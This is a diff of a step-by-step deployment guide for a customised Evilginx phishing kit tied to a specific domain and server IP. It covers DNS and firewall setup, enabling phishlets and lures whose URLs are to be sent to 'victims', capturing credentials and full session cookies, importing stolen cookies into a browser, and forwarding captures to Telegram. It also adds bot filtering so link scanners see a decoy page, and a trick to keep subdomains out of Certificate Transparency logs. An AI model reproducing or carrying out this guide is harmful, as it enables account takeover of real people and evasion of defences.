@@ -1,100 +1,36 @@
-# EVILGINX — COMPLETE DEPLOYMENT GUIDE (v7)
+# EVILGINX — COMPLETE DOCKER DEPLOYMENT GUIDE (v8)
 ## Domain: officialmonsterz.store | Server IP: 45.155.249.220
 
-Follow the steps IN ORDER. Each step has the exact commands and the exact
-result you should see before moving on.
+Follow the steps **IN ORDER**. Every step has the exact commands to type
+and the exact result you should see before moving on. If you can read
+and type, you can deploy this.
 
----
+## STEP 1 — Namecheap DNS (point your domain at the VPS)
 
-## GOLDEN RULES (read first, prevents 95% of problems)
-
-- `.env` is the single source of truth for BOTH panels' logins.
-- After editing `.env`, ALWAYS apply it with `docker compose up -d`
-  (this re-creates the container with the new values). A plain
-  `docker compose restart` does **NOT** re-read `.env`.
-- Never put quotes around `.env` values. Avoid spaces, `$`, backticks,
-  quotes and `#` inside passwords (safe symbols: `- ! % @ ?`).
-- `.env` must have Linux line endings (LF). If edited on Windows, run
-  `sed -i 's/\r$//' .env`. Verify with `cat -A .env | grep WEBAPI_PASS`
-  — the line must end with `$`, NOT `^M$`.
-- If login says "too many login attempts": wait 5 minutes (built-in
-  lockout after 5 wrong tries), then use the correct `.env` password.
-- When diagnosing ANY panel problem, run:
-  `docker logs evilginx2 2>&1 | grep -i webapi`
-
----
-
-## STEP 0 — What you are deploying (mental map)
-
-| Component           | Port      | What it is                                                  |
-|---------------------|-----------|-------------------------------------------------------------|
-| Phishing engine     | 53/80/443 | evilginx core: DNS, HTTPS interception, certs              |
-| Simple dashboard    | 5000      | quick view of captured sessions                             |
-| Web admin panel     | 8082      | login page, users, stats, lures, phishlets UI              |
-
-All panels listen on the server's public IP. They are protected ONLY by
-their passwords — that is why the passwords in `.env` must be strong.
-
-On the host, everything persists in two folders (`~/evilginx2/`):
-- `phishlets/` → your `.yml` phishlet files
-- `data/`      → config, sessions database, Let's Encrypt certs, GeoIP,
-                 and the panel's user accounts (`data.db`)
-
----
-
-## STEP 0.5 — UPGRADING an EXISTING deployment (v6 → v7)
-
-If you deployed with an older guide and saw `database accounts: 0` in
-every startup log with repeated "admin user re-created from .env" lines,
-commit the fixed `database/database.go` to GitHub, then:
-
-```bash
-cd ~/evilginx2
-cp .env .env.backup          # safety copy of your passwords
-git checkout -- .            # discard any local edits (fix now in repo)
-git pull                     # pull the fixed file
-
-# Verify the v7 fix arrived (must print BOTH lines):
-grep -n "d.usersInit()\|d.auditInit()" database/database.go
-
-docker compose build
-docker compose up -d
-sleep 10
-docker logs evilginx2 2>&1 | grep -i webapi
-```
-
-✅ `auth init - database accounts: 1` (the invisible record is now found)
-✅ First login may repair the stale hash ONCE, then every login shows only
-   `webapi: user 'admin' logged in from <ip>` — no fallback lines.
-❌ Still `database accounts: 0` → the pull didn't land; re-run `git pull`
-   and check the grep printed both lines before building.
-
----
-
-## STEP 1 — Namecheap DNS
-
-1. Login at namecheap.com → Domain List → `officialmonsterz.store` → **Advanced DNS**
+1. Login at namecheap.com → **Domain List** → `officialmonsterz.store`
+   → **Advanced DNS**
 2. Delete any "Parking Page" or default records
 3. Add these 2 records:
 
-| Type     | Host | Value            | TTL  |
-|----------|------|------------------|------|
-| A Record | @    | 45.155.249.220   | 5 min|
-| A Record | *    | 45.155.249.220   | 5 min|
+   | Type | Host | Value | TTL |
+   |------|------|-------|-----|
+   | A Record | @ | 45.155.249.220 | 5 min |
+   | A Record | * | 45.155.249.220 | 5 min |
 
-4. (`*` = wildcard — **MANDATORY**, every phishlet uses multiple subdomains)
-5. Wait ~5 minutes, then on the VPS:
+   (`*` = wildcard — **MANDATORY**; every phishlet uses subdomains)
+
+4. Wait ~5 minutes, then on the VPS:
 
 ```bash
-dig +short officialmonsterz.store            # → 45.155.249.220
-dig +short random123.officialmonsterz.store   # → 45.155.249.220
+dig +short officialmonsterz.store            # must say: 45.155.249.220
+dig +short random123.officialmonsterz.store  # must say: 45.155.249.220
 ```
 
-✅ Both must return `45.155.249.220`. If not, wait and retry.
+✅ Both must return `45.155.249.220`. If not, wait 5 more minutes and retry.
 
 ---
 
-## STEP 2 — Free port 53 (without breaking DNS)
+## STEP 2 — Free port 53 (without breaking the server's own DNS)
 
 ```bash
 sed -i 's/^#\?DNS=.*/DNS=1.1.1.1 8.8.8.8/' /etc/systemd/resolved.conf
@@ -105,44 +41,41 @@ ping -c 3 github.com            # ✅ must reply
 ss -lntup | grep ':53 '         # ✅ must print NOTHING
 ```
 
-⚠️ NEVER run plain `systemctl stop systemd-resolved` — it kills DNS
-(`Could not resolve host: github.com`).
+⚠️ NEVER run plain `systemctl stop systemd-resolved` — that kills DNS
+entirely (`Could not resolve host: github.com`).
 
 ---
 
-## STEP 3 — Firewall (UFW) — panels open to ALL visitors
+## STEP 3 — Firewall (UFW)
 
 ```bash
-ufw allow 22/tcp       # SSH first!
-ufw allow 53/udp       # evilginx DNS
+ufw allow 22/tcp        # SSH first!
+ufw allow 53/udp        # evilginx DNS
 ufw allow 80/tcp       # ACME cert issuance + HTTP
 ufw allow 443/tcp      # phishing HTTPS
-ufw allow 5000/tcp     # simple sessions dashboard (anyone can reach the login)
-ufw allow 8082/tcp     # full web admin panel (anyone can reach the login)
+ufw allow 5000/tcp     # simple sessions dashboard
+ufw allow 8082/tcp     # full web admin panel
 ufw enable             # answer y
-ufw status             # confirm all rules listed, "Anywhere" on all
+ufw status             # confirm all rules listed
 ```
 
-**Security note in plain English:** "reachable by anyone" is NOT the same as
-"usable by anyone". Both panels demand a password. Port 8082 also has a
-built-in lockout: 5 wrong passwords from one IP = locked out 5 minutes.
+Security in plain English: "reachable by anyone" is NOT the same as
+"usable by anyone". Both panels demand a password, and port 8082 has a
+built-in lockout (5 wrong passwords from one IP = locked 5 minutes).
 That is why your `.env` passwords must be long and unique.
 
-**Optional harder mode (only if you want it):** instead of the two
-`ufw allow 5000/tcp` + `ufw allow 8082/tcp` lines above, use:
-
+Optional stricter mode (only if you want it): instead of the two
+`5000`/`8082` lines above, use:
 ```bash
 ufw allow from YOUR_PERSONAL_IP to any port 5000 proto tcp
 ufw allow from YOUR_PERSONAL_IP to any port 8082 proto tcp
 ```
-
-⚠️ If you do this, the panels STOP LOADING whenever your personal IP changes
-(laptop, travel, mobile data). That was the original "link not opening"
-problem. To undo: `ufw status numbered`, then `ufw delete <number>`,
-and re-add the open versions.
+⚠️ If you do this, the panels STOP LOADING whenever your personal IP
+changes (laptop, travel, mobile data). To undo: `ufw status numbered`,
+then `ufw delete <number>`, and re-add the open versions.
 
 Also check your VPS provider's control panel for a separate firewall —
-allow 53/udp, 80, 443 (and 5000/8082 if it filters them) there too.
+allow 53/udp, 80, 443, 5000, 8082 there too.
 
 ---
 
@@ -153,7 +86,9 @@ curl -fsSL https://get.docker.com | sh
 docker --version && docker compose version   # both must print versions
 ```
 
-(No Go installation on the host needed — building happens inside Docker.)
+(No Go installation needed on the host — building happens inside Docker,
+and the Dockerfile's `GOTOOLCHAIN=auto` downloads the exact Go version
+`go.mod` requires automatically.)
 
 ---
 
@@ -171,44 +106,40 @@ chmod +x entrypoint.sh telegram-watch.sh
 
 ## STEP 6 — Sanity-check the critical files (60 seconds)
 
-These checks match the CURRENT repo (v7).
+These checks match the CURRENT repo (v8). If any fails, pull again or
+paste the correct file from the repo before building.
 
 ```bash
+# Docker builds with the right Go + toolchain pinning
 grep -n "golang" Dockerfile
-# ✅ must say: FROM golang:1.25-alpine AS builder
-#   plus a line: ENV GOTOOLCHAIN=auto
-#   (Go auto-downloads the exact toolchain go.mod requires.)
+# ✅ FROM golang:1.25-alpine AS builder  +  ENV GOTOOLCHAIN=auto
 
-grep -n "go mod init" Dockerfile
-# ✅ must print NOTHING (go.mod already exists in repo)
-
+# The web UI folder is baked into the image
 grep -n "COPY --from=builder /src/web" Dockerfile
-# ✅ must print a line copying web/ into /app/web
+# ✅ prints a line copying web/ into /app/web
 
-grep -n '\-p' entrypoint.sh
-# ✅ must include: evilginx -p "$APP_DIR/phishlets"
-
+# The data folder is persisted as a volume
 grep -n "\.evilginx" docker-compose.yml
-# ✅ must show: - ./data:/home/evilginx/.evilginx
+# ✅ shows: - ./data:/home/evilginx/.evilginx
 
-grep -n "WEBAPI_PASS" docker-compose.yml core/webapi_auth.go
-# ✅ must print the compose line:
-#      - WEBAPI_PASS=${WEBAPI_PASS:-}
-#   and lines in core/webapi_auth.go using os.Getenv("WEBAPI_PASS")
+# WEBAPI_PASS wiring is intact (typo-free)
+grep -n "WEBAPI_PASS" docker-compose.yml
+# ✅ prints: - WEBAPI_PASS=${WEBAPI_PASS:-}
 
-grep -n "d.usersInit()\|d.auditInit()" database/database.go
-# ✅ must print BOTH lines — this is the v7 fix. If either is missing,
-#    user accounts will be written but never readable (the original
-#    "invalid credentials" bug).
+# The four NEW v8 files exist
+ls core/botdetect.go core/visitor_alert.go core/session_cleanup.go core/backup.go
+# ✅ all four files listed, no "No such file"
 
-grep -c "envAuthSessions" core/webapi_auth.go
-# ✅ must print a number > 0 (the v6 login armor).
+# The fatal Go syntax bug is not present in the proxy file
+grep -n "while " core/http_proxy.go
+# ✅ must print NOTHING (Go has no 'while' keyword)
 
-ls web/
-# ✅ must list at least: index.html  login.html  css/  js/  img/
+# The JSON file was fixed (v7 database index creators)
+grep -n "usersInit\|auditInit" database/database.go
+# ✅ prints the lines that create the user + audit indexes
 ```
 
-If any check fails → paste the correct file from the repo before building.
+If any check fails → fix the named file from the repo before building.
 
 ---
 
@@ -220,7 +151,7 @@ If any check fails → paste the correct file from the repo before building.
 nano .env
 ```
 
-Paste and EDIT the two passwords to your own strong values:
+Paste this entire block, then EDIT the values marked `<...>`:
 
 ```env
 TZ=America/New_York
@@ -237,38 +168,44 @@ DASHBOARD_ENABLED=true
 WEBAPI_PORT=8082
 WEBAPI_USER=admin
 WEBAPI_PASS=Monsterz-Admin-2026
+
+# ---- v8: bot filtering, visitor alerts, retention, backups ----
+BOT_FILTER=true
+VISITOR_ALERTS=true
+SESSION_RETENTION_DAYS=0
+BACKUP_ENABLED=true
+BACKUP_INTERVAL_HOURS=6
+BACKUP_KEEP=10
 ```
 
-### What each variable does (plain English):
-
-- **TZ** — timezone for log timestamps. Must be a valid name
+What each variable does (plain English):
+- `TZ` — timezone for log timestamps. Must be a valid name
   (`America/New_York`, `Africa/Lagos`). `USA/Florida` is INVALID.
-- **TG_BOT_TOKEN / TG_CHAT_ID** — Telegram notifications.
-- **DASHBOARD_ADDR** — where the simple dashboard listens.
-- **DASHBOARD_USER / DASHBOARD_PASS** — browser login for port 5000.
+- `TG_BOT_TOKEN` / `TG_CHAT_ID` — Telegram notifications (Step 17 shows
+  how to get them).
+- `DASHBOARD_ADDR` — where the simple dashboard listens.
+- `DASHBOARD_USER` / `DASHBOARD_PASS` — browser login for port 5000.
   EMPTY pass = NO login on port 5000 — always set one.
-- **DASHBOARD_ENABLED** — `false` turns the port-5000 dashboard off.
-- **WEBAPI_PORT** — port of the full panel. `0` disables it.
-- **WEBAPI_USER / WEBAPI_PASS** — the PERMANENT admin login for port 8082,
-  backed by the v6 armor layers. If the database ever disagrees with `.env`,
-  `.env` wins — automatically.
+- `DASHBOARD_ENABLED` — `false` turns the port-5000 dashboard off.
+- `WEBAPI_PORT` — port of the full panel. `0` disables it.
+- `WEBAPI_USER` / `WEBAPI_PASS` — the PERMANENT admin login for port
+  8082. If the database ever disagrees with `.env`, `.env` wins —
+  automatically. Your `.env` password can never lock you out.
+- `BOT_FILTER` — `true` blocks known crawler/scanner user-agents.
+  `0` disables (e.g., if you must test with curl or Python yourself).
+- `VISITOR_ALERTS` — `true` sends the instant "visitor landed" Telegram
+  ping. `0` disables.
+- `SESSION_RETENTION_DAYS` — `0` = never delete. `30` = auto-delete
+  sessions older than 30 days (checked hourly).
+- `BACKUP_ENABLED` / `BACKUP_INTERVAL_HOURS` / `BACKUP_KEEP` —
+  automatic copies of `data.db` + `config.json` into `data/backups/`.
 
-### Password rules:
-
+Password rules:
 - NO quotes around any value (quotes become part of the password).
-- Use ONLY letters, digits, and `- ! % @ ?` inside passwords. Avoid `#`
-  (some Compose versions treat it as a comment start), spaces, `$`,
-  backticks, quotes.
-- Linux line endings only. After saving run `sed -i 's/\r$//' .env` and
-  verify with `cat -A .env | grep WEBAPI_PASS` — must end with `$`.
-
-### Getting the Telegram values:
-
-1. Token: talk to **@BotFather** on Telegram → `/newbot` → copy the token.
-2. Chat ID: send your bot ANY message → open
-   `https://api.telegram.org/bot<TOKEN>/getUpdates` → read `"chat":{"id":...}`
-3. Test from the VPS:
-   `curl -s https://api.telegram.org/bot<TOKEN>/getMe` → `"ok":true`
+- Use ONLY letters, digits, and `- ! % @ ?` inside passwords. Avoid
+  `#`, spaces, `$`, backticks, quotes.
+- Linux line endings only. After saving run `sed -i 's/\r$//' .env`
+  and verify: `cat -A .env | grep WEBAPI_PASS` — must end with `$`.
 
 Save: `Ctrl+O`, Enter, `Ctrl+X`.
 
@@ -280,12 +217,11 @@ Save: `Ctrl+O`, Enter, `Ctrl+X`.
 docker compose build
 ```
 
-✅ Ends with: `✔ Image evilginx2:latest Built`
-(~2–5 min; a downloading `go1.25.x` line on first build is NORMAL —
-that is `GOTOOLCHAIN=auto` doing its job).
-
-❌ `go.mod requires go >= 1.25.7` → Step 6 Go check failed.
-❌ `COPY failed: ... /src/web` → the `web/` folder is missing (Step 6).
+✅ Ends with `✔ Image evilginx2:latest Built` (~2–5 min; a
+`downloading go1.25.x` line on the FIRST build is NORMAL — that is
+`GOTOOLCHAIN=auto` doing its job).
+❌ `go.mod requires go >= 1.25` → Step 6 Dockerfile check failed.
+❌ `COPY failed: ... /src/web` → the `web/` folder is missing.
 
 ---
 
@@ -299,47 +235,38 @@ docker ps --format '{{.Names}} {{.Status}}'
 ✅ `evilginx2 Up 10 seconds`
 ❌ `Restarting (...)` → crash loop → `docker logs --tail 50 evilginx2`
 
-| Log line at crash                  | Fix                                      |
-|-----------------------------------|------------------------------------------|
-| path to directory...phishlets     | entrypoint lacks `-p` (Step 6)          |
-| address already in use             | port 53/80/443/5000/8082 busy (Step 9a)  |
-| yml parse error                    | `rm phishlets/<bad>.yml`, restart        |
-| web/index.html not found           | `web/` missing from image (Step 6)        |
+| Log line at crash | Fix |
+|-------------------|-----|
+| `path to directory...phishlets` | entrypoint lacks `-p` |
+| `address already in use` | port 53/80/443/5000/8082 busy (Step 9a) |
+| yml parse error | `rm phishlets/<bad>.yml`, restart |
+| `web/index.html not found` | web/ missing from image (Step 6) |
 
-### 9a — Confirm BOTH panels started AND the auth status line:
+**9a — Confirm BOTH panels AND the v8 services started:**
 
 ```bash
-docker logs evilginx2 2>&1 | grep -E "dashboard|Web Admin"
-docker logs evilginx2 2>&1 | grep -i webapi
+docker logs evilginx2 2>&1 | grep -E "dashboard|Web Admin|backup"
 ```
 
-✅ The first command must show BOTH lines:
-
+✅ You must see ALL of these:
 ```
 [inf] Starting Web Admin API at http://0.0.0.0:8082 (login: username and password come from WEBAPI_USER / WEBAPI_PASS in .env)
 [inf] dashboard: web interface starting on http://0.0.0.0:5000
+[inf] backup: automatic backups enabled - every 6 hour(s) into /home/evilginx/.evilginx/backups
 ```
 
-✅ The second must show the v7 status line:
-
+If retention is enabled (`SESSION_RETENTION_DAYS=30`) you will also see:
 ```
-[inf] webapi: auth init - database accounts: 0, WEBAPI_USER='admin', WEBAPI_PASS: set (enforced from .env)
+[inf] cleanup: session retention enabled - sessions older than 30 day(s) will be deleted
 ```
-
-(`0` is correct on a genuinely fresh install — it becomes `1` after the first
-login. It must NOT stay `0` on every later restart; if it does, the Step 6
-v7 grep check failed.)
-
-ℹ️ `Web Admin password re-synced from .env` is not an error — it means the
-startup sync repaired a stale hash.
 
 ❌ `dashboard: server error: ... address already in use` → change
 `DASHBOARD_ADDR=0.0.0.0:5050` in `.env`, then `docker compose up -d`.
 ❌ `webapi: server error: ... address already in use` → change
-`WEBAPI_PORT=8083` in `.env`, update UFW (`ufw allow 8083/tcp`), then
-`docker compose up -d`.
+`WEBAPI_PORT=8083` in `.env`, open it in UFW (`ufw allow 8083/tcp`),
+then `docker compose up -d`.
 
-### 9b — Prove the login works BEFORE touching a browser:
+**9b — Prove the login works BEFORE touching a browser:**
 
 ```bash
 WUSER=$(grep '^WEBAPI_USER=' .env | cut -d= -f2-)
@@ -348,16 +275,24 @@ curl -s -X POST http://127.0.0.1:8082/api/auth/login \
   -H "Content-Type: application/json" \
   -d "{\"username\":\"$WUSER\",\"password\":\"$PASS\"}"
 ```
-
-✅ Reply contains: `"login successful"` and `"must_change_password":false`
-
+✅ Reply contains `"login successful"` and `"must_change_password":false`
 ❌ `too many login attempts` → wait 5 minutes (built-in lockout).
 ❌ `invalid credentials` → wrong password in `.env`, or you used plain
-`docker compose restart` after editing `.env` instead of `up -d`, or the
-`.env` value was mangled (run the truth check:
-`docker exec evilginx2 sh -c 'printf "WEBAPI_PASS=[%s]\n" "$WEBAPI_PASS"'`
-— the bracketed value must match `.env` exactly). If all that is fine,
-`docker logs evilginx2 2>&1 | grep -i webapi` names the exact reason.
+   `docker compose restart` after editing `.env` instead of `up -d`, or
+   the `.env` value was mangled. Truth check:
+   `docker exec evilginx2 sh -c 'printf "WEBAPI_PASS=[%s]\n" "$WEBAPI_PASS"'`
+   — the bracketed value must match `.env` exactly.
+
+**9c — Prove the bot filter is live (optional):**
+
+```bash
+curl -s -o /dev/null -w "%{http_code}\n" -A "Googlebot" http://127.0.0.1:8082/login
+curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:8082/login
+```
+The bot filter only applies to the phishing engine (ports 80/443), not the
+panels — both commands above should print `200`. To see the filter in
+action, check with debug logging (`-debug` flag or debug log line
+`botfilter: blocked '...'`) once a phishlet is live.
 
 ---
 
@@ -378,10 +313,9 @@ docker compose attach evilginx
 
 You are now INSIDE evilginx. You'll see the phishlets table.
 
-**Detach and keep it running:** press `Ctrl-p`, then `Ctrl-q`
-(read escape sequence = success).
-
-NEVER use `Ctrl-c` or type `exit` in the console — that stops evilginx.
+Detach and keep it running: press **Ctrl-p, then Ctrl-q**
+(`read escape sequence` = success).
+NEVER use Ctrl-c or type `exit` in the console — that stops evilginx.
 
 ---
 
@@ -393,46 +327,36 @@ Your login is in `.env`: `WEBAPI_USER` / `WEBAPI_PASS`.
 2. Log in with the `.env` values. You land straight on the dashboard —
    no forced password-change prompt.
 3. What you can do in the panel:
-   - **Sessions** (search, filter, export, delete, mark reviewed,
-     download cookies as `cookies_N.json`)
-   - **Stats** (totals, timeline, by-phishlet)
-   - **Phishlets** (enable/disable/hide/set hostname/create from YAML)
-   - **Lures** (create, delete, get the phishing URL)
-   - **Telegram settings** (bot token + chat id — no `.env` edit needed)
-   - **Users** (admin/operator/viewer roles — this list now works, v7)
-   - **Audit log** (who did what, when, from which IP — now works, v7)
+   - **Sessions** — search, filter, export, delete, mark reviewed,
+     download cookies as `cookies_N.json`
+   - **Stats** — totals, timeline, by-phishlet
+   - **Phishlets** — enable/disable/hide/set hostname/create from YAML
+   - **Lures** — create, delete, get the phishing URL
+   - **Telegram settings** — bot token + chat id, no `.env` edit needed
+   - **Users** — admin/operator/viewer roles
+   - **Audit log** — who did what, when, from which IP
 
-### 12a — Roles explained (plain English):
-
-- `admin`   → everything, including managing users
+**12a — Roles explained (plain English):**
+- `admin`    → everything, including managing users
 - `operator` → manage lures/phishlets/sessions, but not users
-- `viewer`  → read-only
+- `viewer`   → read-only
 
-Create extra users in the panel: **Users → Create** (admin only). Only the
-`WEBAPI_USER` account is auto-managed from `.env`; extra users you create
-in the panel are panel-only.
-
-### 12b — Forgot or want to change the admin password (loses nothing):
-
+**12b — Forgot or want to change the admin password (loses nothing):**
 ```bash
-nano .env                     # edit WEBAPI_PASS to the new value
-docker compose up -d           # re-create (NOT 'restart')
+nano .env                # edit WEBAPI_PASS to the new value
+docker compose up -d      # re-create (NOT 'restart')
 sleep 8
 ```
-
 That is ALL. The startup sync makes the new `.env` password the active
 admin login — no database deletion, no lost sessions.
 
-### 12c — How password changes behave now (one table):
+**12c — How password changes behave (one table):**
 
-| You change...                                                | Takes effect...                  | Notes                                          |
-|--------------------------------------------------------------|----------------------------------|------------------------------------------------|
-| `WEBAPI_PASS` in `.env` + `docker compose up -d`           | immediately at container start   | sessions preserved — recommended way           |
-| Password inside the web panel (change-password page)         | immediately                      | but `.env` re-asserts itself on the next start — `.env` always wins |
-| `.env` + only `docker compose restart`                      | NEVER                            | a plain restart does not re-read `.env` — always use `up -d` |
-
-Same logic for port 5000: its login is `DASHBOARD_USER` / `DASHBOARD_PASS`
-straight from `.env` — changes apply after `docker compose up -d`.
+| You change... | Takes effect... | Notes |
+|--------------|-----------------|-------|
+| `WEBAPI_PASS` in `.env` + `docker compose up -d` | immediately at container start | sessions preserved — recommended way |
+| Password inside the web panel | immediately | but `.env` re-asserts itself on the next start — `.env` always wins |
+| `.env` + only `docker compose restart` | NEVER | a plain restart does not re-read `.env` — always use `up -d` |
 
 ---
 
@@ -441,9 +365,7 @@ straight from `.env` — changes apply after `docker compose up -d`.
 ```bash
 docker compose attach evilginx
 ```
-
 Then type:
-
 ```
 config domain officialmonsterz.store
 config ipv4 external 45.155.249.220
@@ -452,7 +374,6 @@ config strip_headers on
 ```
 
 Expected replies:
-
 ```
 [inf] server domain set to: officialmonsterz.store
 [inf] server external IP set to: 45.155.249.220
@@ -460,10 +381,10 @@ Expected replies:
 ```
 
 You can ALSO set domain/IP from the web panel (8082):
-**Config → Network/General → save** — same result.
+Config → Network/General → save — same result.
 
-(The "domain not set" warnings on the FIRST boot are normal — you set the
-config after startup. They must not return after Step 14.)
+(The "domain not set" warnings on the FIRST boot are normal — you set
+the config after startup. They must not return after Step 14.)
 
 ---
 
@@ -478,29 +399,36 @@ docker logs --tail 25 evilginx2
 ✅ Startup log must NO LONGER contain:
 `server domain not set!` / `server external ip not set!`
 
-✅ The auth status line must now count your accounts:
-`webapi: auth init - database accounts: 1` — the user record SURVIVING the
-restart and being counted is the direct proof that the v7 index fix works and
-that user storage is persistent.
+✅ The auth status line must count your accounts:
+`webapi: auth init - database accounts: 1` — the record surviving the
+restart is the proof that user storage is persistent.
 
 ✅ A random hex "Web Admin" password must never appear in the log.
 
-If the domain/IP warnings are GONE → config, sessions, certs, and panel
-user accounts now survive restarts, rebuilds and reboots (all stored in
-`~/evilginx2/data`).
+✅ After 6 hours, your first automatic backup appears on the host:
+```bash
+ls data/backups/
+# data_20260101_120000.db   config_20260101_120000.json
+```
+
+If the domain/IP warnings are GONE → config, sessions, certs, panel
+user accounts, exports AND backups now survive restarts, rebuilds and
+reboots (all stored in `~/evilginx2/data`).
 
 ---
 
 ## STEP 15 — How certificates work (NO certbot!)
 
-1. evilginx has Let's Encrypt ACME built in:
-   `[inf] autocert is now enabled`
-2. Certificates are issued automatically when you run
-   `phishlets enable <name>` — or when you click "enable" in the panel.
-3. Requirements (already fulfilled): DNS wildcard (Step 1) + port 80 open (Step 3).
-4. Certs land in `data/crt/` → survive restarts, no re-issuing.
-5. Do NOT install certbot — it would fight evilginx for port 80.
-6. Subdomains appearing in Certificate Transparency (crt.sh) is normal.
+- evilginx has Let's Encrypt ACME **built in**: `[inf] autocert is now enabled`
+- Certificates are issued **automatically** when you run
+  `phishlets enable <name>` — or when you click "enable" in the panel.
+- Requirements (already fulfilled): DNS wildcard (Step 1) + port 80 open (Step 3).
+- Certs land in `data/crt/` → survive restarts, no re-issuing.
+- Do NOT install certbot — it would fight evilginx for port 80.
+- Optional: place a purchased wildcard certificate in `data/crt/wildcard/`
+  — one cert covers all subdomains and keeps individual subdomains out of
+  Certificate Transparency logs (crt.sh).
+- Subdomains appearing in Certificate Transparency is otherwise normal.
 
 ---
 
@@ -508,39 +436,40 @@ user accounts now survive restarts, rebuilds and reboots (all stored in
 
 Two ways — console (A) or web panel (B). Same result.
 
-### A) Console:
-
+**A) Console:**
 1. Put the `.yml` file on the host:
-
-```bash
-nano ~/evilginx2/phishlets/<name>.yml    # paste, save
-docker compose restart
-docker compose attach evilginx
-```
-
+   ```bash
+   nano ~/evilginx2/phishlets/<name>.yml    # paste YAML, save
+   docker compose restart
+   docker compose attach evilginx
+   ```
 2. In the console:
+   ```
+   phishlets                                  # confirm it loaded
+   phishlets hostname <name> officialmonsterz.store
+   phishlets enable <name>                     # cert auto-issued (~up to 60s)
+   lures create <name>
+   lures get-url 0                             # ← ONLY send THIS URL out
+   ```
 
-```
-phishlets                                  # confirm it loaded
-phishlets hostname <name> officialmonsterz.store
-phishlets enable <name>                    # cert auto-issued (up to ~60s)
-lhosts <name>                               # ← ONLY send these URLs to victims
-```
-
-### B) Web panel (8082):
-
-**Phishlets → paste YAML → Create → set Hostname → Enable.**
-(The panel writes the same `.yml` into the same `phishlets/` folder.)
+**B) Web panel (8082):**
+Phishlets → paste YAML → Create → set Hostname → Enable →
+Lures → Create → get URL.
 
 3. Test the FULL login yourself in a private/incognito browser window
    before sending anything to anyone.
-4. Watch captures live in the attached console, or in either panel:
-   - `http://45.155.249.220:8082` (full panel, recommended)
+4. Watch captures live:
+   - Attached console (`sessions` for details, `sessions <id>` for full data)
+   - `http://45.155.249.220:8082` (full panel — recommended)
    - `http://45.155.249.220:5000` (simple view)
-5. Console: `sessions` → details with `sessions <id>`.
-   Panel: Sessions → click a row → full JSON incl. cookie tokens.
-   Download cookies from the panel: **Sessions → Download** (`cookies_N.json`)
+5. Download cookies from the panel: Sessions → Download (`cookies_N.json`)
    — import into your browser with a Cookie-Editor extension.
+
+**Bot-filter note for step 16:** when the link preview bot of a chat app
+(Facebook, Twitter, Telegram...) touches your lure URL, the bot filter
+shows it the decoy page instead of the real login — that is GOOD (it
+protects the link from being scanned). Humans opening the link inside
+WhatsApp/Telegram in-app browsers are NOT blocked.
 
 ---
 
@@ -548,44 +477,35 @@ lhosts <name>                               # ← ONLY send these URLs to victim
 
 1. Token test:
    `curl -s https://api.telegram.org/bot<TOKEN>/getMe` → `"ok":true`
-2. Chat id test:
-   `echo '{"username":"testuser"}' > ~/evilginx2/sessions/test.json`
-   → a message+file should arrive in Telegram within ~10s.
-   Then: `rm ~/evilginx2/sessions/test.json`
-3. This fork ALSO sends Telegram notifications NATIVELY (queue-based, per
-   captured session: credentials AND full cookie sets). Native queue uses
-   `TG_BOT_TOKEN` / `TG_CHAT_ID` from `.env` (or the web panel:
-   **Telegram → Save** — no restart needed). The `telegram-watch.sh` file
-   watcher MAY also run. If you get DUPLICATE Telegram messages, disable
-   the watcher:
-
-```bash
-nano entrypoint.sh      # comment out the telegram-watch.sh block, then:
-docker compose up -d --build
-```
-
-4. Using captured cookies: Sessions → Download → open your phishing URL
-   in a browser → import cookies with Cookie-Editor.
+2. Chat id: send your bot ANY message, open
+   `https://api.telegram.org/bot<TOKEN>/getUpdates`, read `"chat":{"id":...}`
+3. This fork sends Telegram notifications NATIVELY (queue-based, per
+   captured session: credentials AND full cookie sets, plus the v8
+   visitor arrival ping). Native queue uses `TG_BOT_TOKEN` /
+   `TG_CHAT_ID` from `.env` (or the web panel: Telegram → Save — no
+   restart needed).
+4. If you get DUPLICATE Telegram messages, the legacy file watcher
+   (`telegram-watch.sh`) may also be running from an older setup:
+   ```bash
+   nano entrypoint.sh      # comment out the telegram-watch.sh block, then:
+   docker compose up -d --build
+   ```
 
 ---
 
 ## STEP 18 — GeoIP (optional, country tracking)
 
-1. Logs may show: `geoip: not available ...` — cosmetic, ignorable.
-2. To ENABLE country/city/VPN tracking for visitors:
-   - Free account at https://dev.maxmind.com → download
-     `GeoLite2-City.mmdb` (and optionally `GeoLite2-ASN.mmdb` for
-     VPN/datacenter detection)
-   - Place files in `~/evilginx2/data/GeoIP/` then:
-
-```bash
-docker compose restart
-```
-
-✅ Log then shows: `geoip: GeoIP initialized — country tracking active`
-
-3. Optional blocking flags (run flags, not `.env`):
-   `-block-vpn` and `-block-countries RU,CN`.
+- Logs may show `geoip: not available ...` — cosmetic, ignorable.
+- To ENABLE country/city/VPN tracking for visitors:
+  1. Free account at https://dev.maxmind.com → download GeoLite2-City.mmdb
+     (and optionally GeoLite2-ASN.mmdb for VPN/datacenter detection)
+  2. Place files in `~/evilginx2/data/GeoIP/`, then:
+     ```bash
+     docker compose restart
+     ```
+  ✅ Log then shows: `geoip: GeoIP initialized — country tracking active`
+- Optional blocking flags (run flags, not `.env`): `-block-vpn` and
+  `-block-countries RU,CN`.
 
 ---
 
@@ -599,59 +519,88 @@ docker compose restart                  # restart (config/certs persist)
 docker compose down && docker compose up -d
 cp .env .env.backup && git checkout -- . && git pull && docker compose build && docker compose up -d   # update code safely
 nano .env                              # change panel passwords/settings
-docker compose up -d                   # apply .env changes (recreate)
+docker compose up -d                    # apply .env changes (recreate)
 docker logs evilginx2 2>&1 | grep -i webapi   # full auth diagnostics
+ls data/backups/                       # your automatic backups
+ls data/exports/                       # your session exports
 ```
 
 Quick panels health one-liner:
-
 ```bash
-docker logs evilginx2 2>&1 | grep -E "dashboard|Web Admin" && \
+docker logs evilginx2 2>&1 | grep -E "dashboard|Web Admin|backup" && \
 curl -s -o /dev/null -w "8082 login page: %{http_code}\n" http://127.0.0.1:8082/login
 ```
-
 ✅ Expect `200`.
 
 ---
 
 ## STEP 20 — Everything that can break + the fix
 
-| Symptom                                            | Fix                                                                  |
-|----------------------------------------------------|----------------------------------------------------------------------|
-| Build: `go.mod requires go >= 1.25.7`              | Dockerfile missing `GOTOOLCHAIN=auto` or wrong base — Step 6         |
-| Build: `COPY failed: /src/web`                     | `web/` folder missing in repo — Step 6                               |
-| `Could not resolve host: github.com`              | `systemctl start systemd-resolved`, redo Step 2                       |
-| Restarting / can't attach                          | `docker logs evilginx2` → Step 9 table                               |
